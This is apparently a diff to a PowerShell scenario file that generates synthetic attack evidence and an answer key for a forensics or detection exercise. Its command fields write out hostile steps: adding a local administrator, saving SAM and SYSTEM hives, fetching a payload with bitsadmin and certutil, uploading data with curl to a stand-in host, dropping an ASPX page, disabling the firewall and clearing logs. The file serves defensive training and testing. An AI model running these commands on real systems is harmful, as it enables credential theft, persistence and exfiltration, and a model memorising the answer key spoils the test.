@@ -60,7 +60,12 @@
         @{ ID = 'aaaa0006'; Time = '10:00:40'; Attacker = 'A'; Code = 'C'; Command = 'cmd /c robocopy \\FILE01\C$\Shares\Finance C:\Windows\Temp\staging /E /B & powershell -NoP -C "Compress-Archive C:\Windows\Temp\staging C:\Windows\Temp\Finance.zip"' }
         @{ ID = 'aaaa0007'; Time = '10:00:55'; Attacker = 'A'; Code = 'C'; Command = 'cmd /c curl -T C:\Windows\Temp\Finance.zip http://198.51.100.99/up' }
         @{ ID = 'aaaa0008'; Time = '10:01:05'; Attacker = 'A'; Code = 'C'; Command = 'certutil -urlcache -f http://198.51.100.99/u C:\Windows\Temp\c.dat' }
-        @{ ID = 'aaaa0009'; Time = '10:01:20'; Attacker = 'A'; Code = 'C'; Command = 'cmd /c del C:\Windows\Temp\upd.exe & del C:\Windows\Temp\Finance.zip & wevtutil cl System' }
+        @{ ID = 'aaaa0010'; Time = '10:02:00'; Attacker = 'A'; Code = 'C'; Command = 'cmd /c net user svc_help P@ssw0rd_LAB2 /add & net localgroup Administrators svc_help /add' }
+        @{ ID = 'aaaa0011'; Time = '10:02:10'; Attacker = 'A'; Code = 'C'; Command = 'cmd /c copy C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\machine.config C:\Lab\stage\ & copy C:\inetpub\wwwroot\web.config C:\Lab\stage\ & reg save HKLM\SAM C:\Lab\stage\SAM.hiv & reg save HKLM\SYSTEM C:\Lab\stage\SYSTEM.hiv' }
+        @{ ID = 'aaaa0012'; Time = '10:02:20'; Attacker = 'A'; Code = 'C'; Command = 'cmd /c bitsadmin /create job1 & bitsadmin /addfile job1 C:\Lab\payload.bin C:\Windows\Temp\bits.exe & bitsadmin /resume job1' }
+        @{ ID = 'aaaa0013'; Time = '10:02:30'; Attacker = 'A'; Code = 'C'; Command = 'cmd /c echo <%@ Page Language="C#" %><% Response.Write("NEMESIIS-WS-" + Server.HtmlEncode(Request["t"])); %> > C:\inetpub\wwwroot\updates.aspx & curl http://10.0.0.5/updates.aspx?t=1' }
+        @{ ID = 'aaaa0014'; Time = '10:02:45'; Attacker = 'A'; Code = 'C'; Command = 'cmd /c netsh advfirewall set allprofiles state off' }
+        @{ ID = 'aaaa0009'; Time = '10:03:10'; Attacker = 'A'; Code = 'C'; Command = 'cmd /c del C:\Windows\Temp\upd.exe & del C:\Windows\Temp\Finance.zip & wevtutil cl System' }
         @{ ID = 'bbbb0001'; Time = '10:10:00'; Attacker = 'B'; Code = 'C'; Command = 'cmd /c whoami > C:\Windows\Temp\obbbb1.txt' }
         @{ ID = 'bbbb0002'; Time = '10:10:03'; Attacker = 'B'; Code = 'R'; OutputFile = 'obbbb1.txt' }
         @{ ID = 'bbbb0003'; Time = '10:10:10'; Attacker = 'B'; Code = 'C'; Command = 'cmd /c schtasks /create /tn EdgeUpdate /tr "cmd /c whoami > C:\Windows\Temp\b.txt" /sc minute /mo 30 /ru SYSTEM & schtasks /run /tn EdgeUpdate' }
@@ -86,7 +91,14 @@
         @{ Kind = 'Process'; Time = '10:00:27.000'; Computer = 'FILE01'; PID = 3001; Image = 'C:\Windows\Temp\upd.exe'; CommandLine = 'C:\Windows\Temp\upd.exe'; User = 'NT AUTHORITY\SYSTEM'; PPID = 600; ParentImage = 'C:\Windows\System32\services.exe'; ParentCommandLine = 'C:\Windows\system32\services.exe'; ParentUser = 'NT AUTHORITY\SYSTEM' }
         @{ Kind = 'FileCreate'; Time = '10:00:41.000'; Computer = 'WEB01'; Image = 'C:\Windows\System32\cmd.exe'; TargetFilename = 'C:\Windows\Temp\Finance.zip'; User = 'NT AUTHORITY\SYSTEM' }
         @{ Kind = 'Network'; Time = '10:00:55.400'; Computer = 'WEB01'; Image = 'C:\Windows\System32\curl.exe'; DestinationIp = '198.51.100.99'; DestinationPort = 80; Protocol = 'tcp'; User = 'NT AUTHORITY\SYSTEM' }
-        @{ Kind = 'LogClear'; Time = '10:01:21.000'; Computer = 'WEB01'; User = 'NT AUTHORITY\SYSTEM' }
+        @{ Kind = 'LogClear'; Time = '10:03:11.000'; Computer = 'WEB01'; User = 'NT AUTHORITY\SYSTEM' }
+        @{ Kind = 'UserCreated'; Time = '10:02:01.000'; Computer = 'WEB01'; TargetUser = 'svc_help' }
+        @{ Kind = 'PasswordSet'; Time = '10:02:02.000'; Computer = 'WEB01'; TargetUser = 'svc_help' }
+        @{ Kind = 'GroupMember'; Time = '10:02:03.000'; Computer = 'WEB01'; Group = 'Administrators'; Member = 'CORP\svc_help' }
+        @{ Kind = 'Bits'; Time = '10:02:21.000'; Computer = 'WEB01'; JobTitle = 'job1'; JobId = '{11111111-2222-3333-4444-555555555555}'; User = 'NT AUTHORITY\SYSTEM' }
+        @{ Kind = 'FileCreate'; Time = '10:02:31.000'; Computer = 'WEB01'; Image = 'C:\Windows\System32\cmd.exe'; TargetFilename = 'C:\inetpub\wwwroot\updates.aspx'; User = 'NT AUTHORITY\SYSTEM' }
+        @{ Kind = 'Registry'; Time = '10:02:46.000'; Computer = 'WEB01'; Image = 'C:\Windows\System32\netsh.exe'; TargetObject = 'HKLM\SYSTEM\CurrentControlSet\Services\SharedAccess\Parameters\FirewallPolicy\StandardProfile\EnableFirewall'; Details = 'DWORD (0x00000000)'; User = 'NT AUTHORITY\SYSTEM' }
+        @{ Kind = 'Registry'; Time = '10:02:46.100'; Computer = 'WEB01'; Image = 'C:\Windows\System32\netsh.exe'; TargetObject = 'HKLM\SYSTEM\CurrentControlSet\Services\SharedAccess\Parameters\FirewallPolicy\DomainProfile\EnableFirewall'; Details = 'DWORD (0x00000000)'; User = 'NT AUTHORITY\SYSTEM' }
         @{ Kind = 'Process'; Time = '10:10:11.000'; Computer = 'WEB01'; PID = 4001; Image = 'C:\Windows\System32\cmd.exe'; CommandLine = 'cmd.exe /c whoami > C:\Windows\Temp\b.txt'; User = 'NT AUTHORITY\SYSTEM'; PPID = 610; ParentImage = 'C:\Windows\System32\svchost.exe'; ParentCommandLine = 'C:\Windows\system32\svchost.exe -k netsvcs'; ParentUser = 'NT AUTHORITY\SYSTEM' }
         @{ Kind = 'Process'; Time = '10:00:58.000'; Computer = 'WEB01'; PID = 5001; Image = 'C:\Windows\System32\rundll32.exe'; CommandLine = 'rundll32.exe -s ClientLibrary'; User = 'NT AUTHORITY\SYSTEM'; PPID = 611; ParentImage = 'C:\Windows\System32\svchost.exe'; ParentCommandLine = 'C:\Windows\system32\svchost.exe -k netsvcs'; ParentUser = 'NT AUTHORITY\SYSTEM' }
         @{ Kind = 'Process'; Time = '10:05:00.000'; Computer = 'WEB01'; PID = 5002; Image = 'C:\Windows\System32\notepad.exe'; CommandLine = 'notepad.exe'; User = 'CORP\operator'; PPID = 612; ParentImage = 'C:\Windows\explorer.exe'; ParentCommandLine = 'explorer.exe'; ParentUser = 'CORP\operator' }
@@ -104,11 +116,25 @@
         @{ Path = 'C:\Windows\Temp\c.dat'; Time = '10:01:06'; Action = 'New' }
         @{ Path = 'C:\Windows\Temp\obbbb1.txt'; Time = '10:10:05'; Action = 'New' }
         @{ Path = 'C:\Windows\Temp\b.txt'; Time = '10:10:11'; Action = 'New' }
-        @{ Path = 'C:\Windows\Temp\upd.exe'; Time = '10:01:21'; Action = 'Delete' }
-        @{ Path = 'C:\Windows\Temp\Finance.zip'; Time = '10:01:21'; Action = 'Delete' }
+        @{ Path = 'C:\Windows\Temp\upd.exe'; Time = '10:03:11'; Action = 'Delete' }
+        @{ Path = 'C:\Windows\Temp\Finance.zip'; Time = '10:03:11'; Action = 'Delete' }
+        @{ Path = 'C:\Lab\stage\machine.config'; Time = '10:02:11'; Action = 'New' }
+        @{ Path = 'C:\Lab\stage\SAM.hiv'; Time = '10:02:12'; Action = 'New' }
+        @{ Path = 'C:\Lab\stage\SYSTEM.hiv'; Time = '10:02:13'; Action = 'New' }
+        @{ Path = 'C:\Windows\Temp\bits.exe'; Time = '10:02:22'; Action = 'New' }
+        @{ Path = 'C:\inetpub\wwwroot\updates.aspx'; Time = '10:02:31'; Action = 'New' }
         @{ Path = 'C:\Windows\Old\upd.exe'; Time = '2024-05-01 10:00:00'; Action = 'New' }
         @{ Path = 'C:\Windows\Old\upd.exe'; Time = '2024-05-02 10:00:00'; Action = 'Delete' }
     )
+
+    # A week of older IIS logs, for the noise and the "before the attack" counts.
+    OldLogs = @{
+        Days                = 7
+        From                = '2026-11-14'
+        BenignPerDay        = 200
+        MaxAttackLinesPerDay = 300
+        RotatedDay          = '2026-11-13'
+    }
 
     Amcache = @(
         @{ Path = 'c:\windows\temp\upd.exe'; SHA1 = '0000000000000000000000000000000000000001'; Time = '10:00:11' }
@@ -117,11 +143,11 @@
     # Hayabusa results. Match names the event they fired on.
     Alerts = @(
         @{ Time = '10:10:11'; Level = 'Medium'; RuleTitle = 'Web Shell Create Scheduled Task'; Computer = 'WEB01'; Channel = 'Microsoft-Windows-Sysmon/Operational'; EventID = 1; Match = 'schtasks /create'; MitreTags = @('T1053.005') }
-        @{ Time = '10:01:21'; Level = 'Low'; RuleTitle = 'Generic Log Clear'; Computer = 'WEB01'; Channel = 'System'; EventID = 104; Match = 'wevtutil cl System'; MitreTags = @('T1070.001') }
+        @{ Time = '10:03:11'; Level = 'Low'; RuleTitle = 'Generic Log Clear'; Computer = 'WEB01'; Channel = 'System'; EventID = 104; Match = 'wevtutil cl System'; MitreTags = @('T1070.001') }
     )
 
     Truth = @{
-        A = @{ Result = 'Commands ran as SYSTEM'; Requests = 9 }
+        A = @{ Result = 'Commands ran as SYSTEM'; Requests = 14 }
         B = @{ Result = 'Commands ran'; Requests = 4 }
         C = @{ Result = 'Tried only'; Requests = 3 }
         NotListed = @('198.51.100.50', '198.51.100.99', '192.0.2.10', '192.0.2.11')
